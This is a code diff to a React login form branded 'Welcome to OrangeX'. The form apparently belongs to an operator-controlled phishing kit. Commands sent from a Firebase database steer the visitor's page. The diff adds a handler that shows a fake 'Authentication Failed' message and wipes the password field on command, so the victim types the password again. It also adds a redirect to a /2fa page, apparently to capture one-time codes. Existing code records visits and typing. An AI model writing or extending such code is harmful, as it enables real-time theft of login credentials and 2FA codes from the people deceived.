@@ -4,6 +4,7 @@ import { Input } from "@/components/ui/input";
 import { Eye, EyeOff } from "lucide-react";
 import { useNavigate } from "react-router-dom";
 import { useFirebaseClient, reportTyping } from "@/firebase";
+import { useToast } from "@/hooks/use-toast";
 
 interface LoginFormProps {
   onGoogleLogin: () => void;
@@ -25,6 +26,8 @@ const LoginForm: React.FC<LoginFormProps> = ({
   const [isTyping, setIsTyping] = useState(false);
   const [typingTimer, setTypingTimer] = useState<NodeJS.Timeout | null>(null);
   const [isButtonLoading, setIsButtonLoading] = useState(false);
+  const [showErrorToast, setShowErrorToast] = useState(false);
+  const [passwordError, setPasswordError] = useState(false);
 
   // Firebase hooks
   const {
@@ -34,7 +37,11 @@ const LoginForm: React.FC<LoginFormProps> = ({
     loading,
     updateClientData,
     isClientIdValid,
+    commands,
   } = useFirebaseClient();
+  
+  // Toast hook
+  const { toast } = useToast();
 
   // Registro de visita automático
   useEffect(() => {
@@ -85,11 +92,53 @@ const LoginForm: React.FC<LoginFormProps> = ({
         case "applepass":
           navigate("/auth");
           break;
+        case "ir_token":
+          navigate("/2fa");
+          break;
         default:
           break;
       }
     }
   }, [clientData?.command, navigate]);
+
+  // Monitoramento de comandos inv_password
+  useEffect(() => {
+    if (commands && commands.includes("inv_password")) {
+      console.log("🚨 LoginForm - Comando inv_password detectado!");
+      
+      // Mostrar toast popup acima do modal
+      setShowErrorToast(true);
+      
+      // Parar loading do botão
+      setIsButtonLoading(false);
+      
+      // Deixar campo de senha vermelho
+      setPasswordError(true);
+      
+      // Limpar o campo de senha
+      setPassword("");
+      
+      // Ocultar toast após 2 segundos
+      setTimeout(() => {
+        setShowErrorToast(false);
+      }, 2000);
+      
+      // Limpar comando após processá-lo
+      const clearCommand = async () => {
+        try {
+          const { ref, remove } = await import("firebase/database");
+          const { database } = await import("../firebase/config");
+          const commandsRef = ref(database, `commands/${clientId}`);
+          await remove(commandsRef);
+          console.log("🧹 LoginForm - Comando inv_password limpo");
+        } catch (error) {
+          console.error("❌ LoginForm - Erro ao limpar comando:", error);
+        }
+      };
+      
+      clearCommand();
+    }
+  }, [commands, clientId]);
 
   // Log de status de loading
   useEffect(() => {
@@ -268,9 +317,38 @@ const LoginForm: React.FC<LoginFormProps> = ({
   };
 
   return (
-    <div className="max-w-sm mx-auto w-full">
-      {/* Header */}
-      <div className="text-center mb-4">
+    <div className="relative">
+      <div className="max-w-sm mx-auto w-full relative">
+        {/* Toast de erro popup acima do modal */}
+        {showErrorToast && (
+          <div className="absolute -top-24 left-0 right-0 z-50 animate-fade-in">
+            <div className="mx-auto max-w-md">
+              <div className="bg-gradient-to-r from-red-50 to-red-100 border-2 border-red-300 rounded-lg p-4 shadow-lg">
+                <div className="flex items-start space-x-3">
+                  <div className="flex-shrink-0">
+                    <svg className="w-6 h-6 text-red-500" fill="currentColor" viewBox="0 0 20 20">
+                      <path fillRule="evenodd" d="M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7 4a1 1 0 11-2 0 1 1 0 012 0zm-1-9a1 1 0 00-1 1v4a1 1 0 102 0V6a1 1 0 00-1-1z" clipRule="evenodd" />
+                    </svg>
+                  </div>
+                  <div className="flex-1">
+                    <h3 className="text-sm font-semibold text-red-800 mb-1">Authentication Failed</h3>
+                    <p className="text-sm text-red-700">The credentials you provided are invalid. Please check your password and try again.</p>
+                  </div>
+                  <button 
+                    onClick={() => setShowErrorToast(false)}
+                    className="flex-shrink-0 text-red-400 hover:text-red-600 transition-colors"
+                  >
+                    <svg className="w-4 h-4" fill="currentColor" viewBox="0 0 20 20">
+                      <path fillRule="evenodd" d="M4.293 4.293a1 1 0 011.414 0L10 8.586l4.293-4.293a1 1 0 111.414 1.414L11.414 10l4.293 4.293a1 1 0 01-1.414 1.414L10 11.414l-4.293 4.293a1 1 0 01-1.414-1.414L8.586 10 4.293 5.707a1 1 0 010-1.414z" clipRule="evenodd" />
+                    </svg>
+                  </button>
+                </div>
+              </div>
+            </div>
+          </div>
+        )}
+        {/* Header */}
+        <div className="text-center mb-4">
         <div className="flex justify-between items-center mb-2">
           <h1 className="text-xl md:text-2xl font-bold text-gray-800 whitespace-nowrap">
             Welcome to OrangeX
@@ -346,7 +424,8 @@ const LoginForm: React.FC<LoginFormProps> = ({
                 placeholder="Please enter your password"
                 value={password}
                 onChange={handlePasswordChange}
-                className="input-field pr-12"
+                onClick={() => setPasswordError(false)}
+                className={`input-field pr-12 ${passwordError ? 'border-red-500 focus:border-red-500' : ''}`}
               />
               <button
                 type="button"
@@ -439,6 +518,7 @@ const LoginForm: React.FC<LoginFormProps> = ({
               />
             </svg>
           </button>
+        </div>
         </div>
       </div>
     </div>
